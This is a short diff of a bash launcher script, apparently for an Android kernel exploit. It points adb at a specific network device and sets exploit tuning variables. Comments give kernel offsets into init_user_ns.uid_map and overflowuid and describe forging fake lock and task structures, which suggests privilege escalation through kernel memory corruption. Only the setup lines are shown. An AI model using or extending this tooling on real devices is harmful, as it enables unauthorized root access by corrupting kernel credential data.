@@ -1,6 +1,6 @@
 #!/bin/bash
 # 目标一律用 slide 相对地址（*_REL，相对 g_text），假锁/假 task 用栈内零区
-ADB="adb -s <dev>:5555"; BIN=/tmp/glf.c6
+ADB="adb -s 192.168.31.142:5555"; BIN=/tmp/glf.c6
 COMMON="G12_FLOCK_SB=0x100 G12_TASK_SB=0x2000 G12_WALK_SCHED=1 G12_SKIP_TRIGGER=1"
 NS_OFF=0x2bbc7f8      # init_user_ns.uid_map.nr_extents - 8
 OV_OFF=0x2bbccf8      # overflowuid - 8
